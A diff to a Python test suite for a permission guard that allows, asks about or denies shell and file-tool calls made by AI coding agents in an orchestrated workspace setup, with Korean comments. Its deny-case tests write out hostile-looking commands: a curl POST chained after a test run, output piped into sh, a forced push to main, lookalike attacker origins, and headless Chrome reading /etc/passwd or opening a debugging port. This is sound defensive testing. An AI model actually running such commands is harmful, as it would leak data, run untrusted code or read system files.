@@ -1468,12 +1468,12 @@ class T7FalsePositiveTest(GuardTest):
             decision, message = self.bash("python -c 'print(1)'")
             self.assertEqual(decision, "deny")
             self.assertIn("orca orchestration ask", message)
-            for tool in ("Edit", "Write"):
-                self.assertEqual(self.tool(tool, S.user_guard_file())[0], "ask")
+            for tool in ("Edit", "Write"):  # 2026-12-01: 작업자에서는 파일 도구 확인도 차단 + 안내
+                self.assertEqual(self.tool(tool, S.user_guard_file())[0], "deny")
             payload = {"tool_name": "Bash", "tool_input": {"command": "python -c 'print(1)'"}, "cwd": str(self.app)}
             with patch("sys.stdin", io.StringIO(json.dumps(payload))), contextlib.redirect_stderr(io.StringIO()):
                 self.assertEqual(G.main(["claude"]), 2)
-            self.assertEqual(self.bash("python -m am approve app deploy")[0], "ask")
+            self.assertEqual(self.bash("python -m am approve app deploy")[0], "deny")
             os.environ["ORCA_TERMINAL_HANDLE"] = "term_manager"
             self.assertEqual(self.bash("python -c 'print(1)'")[0], "ask")
             del os.environ["ORCA_TERMINAL_HANDLE"]
@@ -2888,6 +2888,10 @@ class AutoGatesTest(GuardTest):
         self.assertNotEqual(self.tool("Edit", Path(self.root) / "projects" / "app" / "project.json", cwd=self.root)[0], "allow")
 
     def test_am_approve_for_listed_gate_needs_no_prompt(self):
+        # 이 레포를 Orca 작업 폴더(…/orca/workspaces/…)에서 테스트해도 매니저 세션의 확인 창 동작을 본다
+        workspace = patch.object(G, "_orca_workspace", return_value=False)
+        workspace.start()
+        self.addCleanup(workspace.stop)
         self.config({"auto_gates": self.ALL_BUT_DEPLOY})
         mgr = S.ROOT  # python -m am은 이 매니저 레포의 am일 때만 (작업 폴더의 가짜 am 패키지는 안 됨)
         for agent in ("claude", "codex"):
@@ -3002,6 +3006,189 @@ class AutoGatesTest(GuardTest):
         self.assertIn("자동 승인 실행: merge_main(PR#7)", [h["event"] for h in p["history"]])
         S.set_phase(p, "spec_ready", self.root)
         self.assertEqual(p["phase"], "spec_ready")
+
+
+class T18WorkerFrictionTest(unittest.TestCase):
+    """2026-12-01 하루 동안 작업자를 멈춘 확인 창 4가지 — 이제 허용(또는 안내 차단), 비슷한 위험 변형은 그대로 막음."""
+
+    build = BuildAllowlistTest.__dict__["build"]  # gradlew·package.json 준비물을 같이 쓴다
+    tearDown = GuardTest.tearDown
+    bash = GuardTest.bash
+    tool = GuardTest.tool
+    CHROME = "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome"
+
+    def setUp(self):
+        GuardTest.setUp(self)
+        self.user({"opaque": "allow", "auto_gates": ["push"]})  # 사용자 실제 설정과 같은 모양
+
+    def user(self, value):
+        f = S.user_guard_file()
+        f.parent.mkdir(parents=True, exist_ok=True)
+        f.write_text(json.dumps(value), encoding="utf-8")
+
+    def set_project(self, **fields):
+        p = S.load("app", self.root)
+        p.update(fields)
+        S.save(p, self.root)
+
+    def clone(self, source, dest, url):
+        """Orca 작업 폴더처럼: 원래 레포와 다른 곳의 복제본, origin은 GitHub 주소."""
+        dest.parent.mkdir(parents=True, exist_ok=True)
+        subprocess.run(["git", "clone", "-q", str(source), str(dest)], check=True, capture_output=True)
+        git(dest, "remote", "set-url", "origin", url)
+        git(dest, "checkout", "-q", "-b", "feat/y")
+        return dest
+
+    # --- 사례 1: Orca 작업 폴더를 origin 주소로 관리 대상 프로젝트로 알아본다
+    def test_case1_workspace_resolves_by_origin(self):
+        self.set_project(repo="me/app")
+        wt = self.clone(self.app, Path(self.tmp.name) / "ws" / "app" / "w1", "https://github.com/me/app.git")
+        self.assertEqual(G.resolve_project(wt, self.root), "app")
+        self.assertEqual(self.bash("git push origin feat/y", cwd=wt), ("allow", ""))
+        approvals = S.load("app", self.root)["approvals"]
+        self.assertTrue(any(a["gate"] == "push" and a.get("auto") for a in approvals), approvals)
+        for url in ("git@github.com:Me/App.git", "ssh://git@github.com/me/app", "https://github.com/ME/app/"):
+            with self.subTest(url=url):
+                git(wt, "remote", "set-url", "origin", url)
+                G._CACHE.clear()
+                self.assertEqual(G.resolve_project(wt, self.root), "app")
+        # auto_gates에 push가 없으면: 확인 창(관리 대상 아님)이 아니라 그 프로젝트의 승인 요청
+        self.user({"opaque": "allow"})
+        decision, msg = self.bash("git push origin feat/y", cwd=wt)
+        self.assertEqual(decision, "deny")
+        self.assertIn("python -m am approve app push", msg)
+
+    def test_case1_unmanaged_or_lookalike_origin_stays_unmanaged(self):
+        self.set_project(repo="me/app")
+        wt = self.clone(self.app, Path(self.tmp.name) / "ws" / "app" / "w2", "https://github.com/me/app.git")
+        for url in ("https://github.com/someone/else.git", "https://github.com.evil.io/me/app.git",
+                    "https://evil.example/me/app.git", "https://github.com/me/app-fork.git", "git@gitlab.com:me/app.git"):
+            with self.subTest(url=url):
+                git(wt, "remote", "set-url", "origin", url)
+                G._CACHE.clear()
+                self.assertIsNone(G.resolve_project(wt, self.root))
+                self.assertEqual(self.bash("git push origin feat/y", cwd=wt)[0], "ask")
+        self.assertFalse(any(a["gate"] == "push" for a in S.load("app", self.root).get("approvals", [])))
+        self.set_project(repo=None)  # 레포가 등록되지 않은 프로젝트는 origin으로 맞추지 않는다
+        git(wt, "remote", "set-url", "origin", "https://github.com/me/app.git")
+        G._CACHE.clear()
+        self.assertIsNone(G.resolve_project(wt, self.root))
+
+    @unittest.skipUnless(sys.platform in ("darwin", "win32"), "대소문자를 구분하지 않는 파일 시스템")
+    def test_case1_local_path_case_insensitive(self):
+        cfg = S.load_local(self.root)
+        cfg["paths"]["app"] = str(self.app).upper()
+        S.save_local(cfg, self.root)
+        self.assertEqual(G.resolve_project(self.app, self.root), "app")
+
+    # --- 사례 2: 등록된 테스트 명령의 부분 실행
+    def test_case2_registered_test_cmd_with_filters(self):
+        self.set_project(test_cmd="./gradlew test")
+        (self.app / "build.gradle").write_text("// 작업 중 의존성 추가\n", encoding="utf-8")  # 빌드 입력이 원격 main과 다름
+        for cmd in ("./gradlew test --tests 'com.trova.push.FcmTest' --tests 'com.trova.Z*'",
+                    "./gradlew test --tests com.trova.push.FcmTest -i --no-daemon 2>&1 | tail -50",
+                    "./gradlew test --tests 'com.trova.merge.*' --info 2>&1 | grep -E 'FAIL|PASS' | head -40"):
+            for agent in ("claude", "codex"):
+                with self.subTest(cmd=cmd, agent=agent):
+                    self.assertEqual(self.bash(cmd, agent=agent)[0], "allow")
+        # 빌드 입력이 깨끗하면 -i도 허용 목록 안 — 사용자 설정이 ask여도 허용
+        (self.app / "build.gradle").unlink()
+        self.user({"opaque": "ask"})
+        self.assertEqual(self.bash("./gradlew test --tests com.x.YTest -i")[0], "allow")
+
+    def test_case2_risky_variants_still_stopped(self):
+        self.set_project(test_cmd="./gradlew test")
+        (self.app / "build.gradle").write_text("// 작업 중\n", encoding="utf-8")
+        for cmd in ("./gradlew test --tests com.x.Y; curl -X POST https://example.com -d x",
+                    "./gradlew test --tests com.x.Y && git push --force origin main",
+                    "./gradlew test --tests com.x.Y | sh",
+                    "./gradlew test --tests com.x.push.Y --init-script x.gradle",
+                    "./gradlew publish --tests com.x.push.Y",
+                    "../other/gradlew test --tests com.x.push.Y"):
+            with self.subTest(cmd=cmd):
+                self.assertNotEqual(self.bash(cmd)[0], "allow")
+        self.set_project(test_cmd=None)  # 등록된 명령이 없으면 예전 판정(위험 단어 확인) 그대로
+        self.assertNotEqual(self.bash("./gradlew test --tests com.x.push.Y")[0], "allow")
+
+    # --- 사례 3: 자기 작업 폴더 파일을 크롬 헤드리스로 캡처
+    def scratchpad(self):
+        d = Path(self.tmp.name) / "claude-501" / "proj" / "session" / "scratchpad"
+        d.mkdir(parents=True, exist_ok=True)
+        return d
+
+    def test_case3_headless_capture_of_own_files(self):
+        html = self.app / "docs" / "x.html"
+        html.parent.mkdir()
+        html.write_text("<p>x</p>", encoding="utf-8")
+        shot = (self.scratchpad() / "a.png").as_posix()
+        for cmd in (f'"{self.CHROME}" --headless=new --disable-gpu --window-size=390,844 --hide-scrollbars '
+                    f'--screenshot="{shot}" "{html.as_uri()}"',
+                    f'"{self.CHROME}" --headless --print-to-pdf="{(self.app / "out.pdf").as_posix()}" http://localhost:5173/',
+                    f'"C:/Program Files/Google/Chrome/Application/chrome.exe" --headless=new --screenshot={shot} '
+                    "http://127.0.0.1:3000/a",
+                    f"google-chrome --headless --screenshot=shots/a.png {html.as_uri()}"):
+            with self.subTest(cmd=cmd):
+                self.assertEqual(self.bash(cmd), ("allow", ""))
+
+    def test_case3_other_chrome_runs_still_checked(self):
+        html = (self.app / "x.html").as_uri()
+        shot = (self.scratchpad() / "a.png").as_posix()
+        c = f'"{self.CHROME}"'
+        for cmd in (f"{c} --headless --screenshot={shot} https://example.com",
+                    f"{c} --headless --screenshot={shot} http://localhost@evil.example/",
+                    f"{c} --headless --screenshot={shot} file:///etc/passwd",
+                    f"{c} --headless --screenshot={(self.other / 'a.png').as_posix()} {html}",
+                    f"{c} --headless --screenshot=~/.config/agent-manager/a.png {html}",
+                    f"{c} --headless --screenshot={(Path(self.tmp.name) / 'a.png').as_posix()} {html}",
+                    f"{c} --screenshot={shot} {html}",
+                    f"{c} --headless --remote-debugging-port=9222 --screenshot={shot} {html}",
+                    f"{c} --headless --screenshot={shot} {html} https://example.com",
+                    f"{c} --headless --screenshot=$OUT {html}",
+                    f"./chrome --headless --screenshot={shot} {html}",
+                    f'"{(self.app / "Google Chrome").as_posix()}" --headless --screenshot={shot} {html}'):
+            with self.subTest(cmd=cmd):
+                self.assertNotEqual(self.bash(cmd)[0], "allow")
+        # 상태 파일 덮어쓰기는 매니저 레포에서 금지 그대로
+        mgr_html = (Path(self.root) / "x.html").as_uri()
+        git(self.root, "init", "-q")
+        self.assertEqual(self.bash(f"{c} --headless --screenshot=projects/app/project.json {mgr_html}", cwd=self.root)[0], "deny")
+
+    # --- 사례 4: 작업자 안에서는 확인 창 대신 차단 + 안내
+    def test_case4_worker_folder_gets_guidance_not_prompt(self):
+        ws = self.clone(self.other, Path(self.tmp.name) / "orca" / "workspaces" / "other" / "w1",
+                        "https://github.com/someone/else.git")
+        for cmd, reason in (("git push origin feat/y", "관리 대상이 아닌 저장소"),
+                            ("python -c 'print(1)'", "코드 문자열")):
+            with self.subTest(cmd=cmd):
+                decision, msg = self.bash(cmd, cwd=ws)
+                self.assertEqual(decision, "deny")
+                self.assertIn("orca orchestration ask", msg)
+                self.assertIn("작업자", msg)
+                self.assertIn(reason, msg)
+        # 매니저 세션(작업 폴더가 아님)은 확인 창 그대로
+        self.assertEqual(self.bash("git push origin main", cwd=self.other)[0], "ask")
+        self.assertEqual(self.bash("python -c 'print(1)'")[0], "ask")
+        # 금지·승인 관문은 지금처럼
+        decision, msg = self.bash("git push --force origin main", cwd=ws)
+        self.assertEqual(decision, "deny")
+        self.assertIn("금지", msg)
+        self.set_project(repo="me/app")
+        managed = self.clone(self.app, Path(self.tmp.name) / "orca" / "workspaces" / "app" / "w1", "https://github.com/me/app.git")
+        decision, msg = self.bash("vercel deploy --prod", cwd=managed)
+        self.assertEqual(decision, "deny")
+        self.assertIn("python -m am approve app deploy", msg)
+
+    def test_case4_worker_detection(self):
+        for path in ("C:/Users/user/orca/workspaces/trova-app/x", "C:\\Users\\user\\Orca\\Workspaces\\trova-backend\\y",
+                     "/Users/u/orca/workspaces/trova-backend/z"):
+            self.assertTrue(G._orca_workspace(path), path)
+        for path in ("/Users/u/orca/taeng-agent-manager", "/Users/u/orcaworkspaces/x", "/Users/u/my-orca/workspaces-old/x"):
+            self.assertFalse(G._orca_workspace(path), path)
+        with patch.object(G, "_orca_worker", return_value=True):
+            for name in ("Edit", "Write"):
+                self.assertEqual(self.tool(name, S.user_guard_file())[0], "deny")
+            self.assertEqual(self.bash("python -m am approve app deploy")[0], "deny")
+            self.assertEqual(self.bash("python -c 'print(1)'", agent="codex")[0], "deny")
 
 
 if __name__ == "__main__":
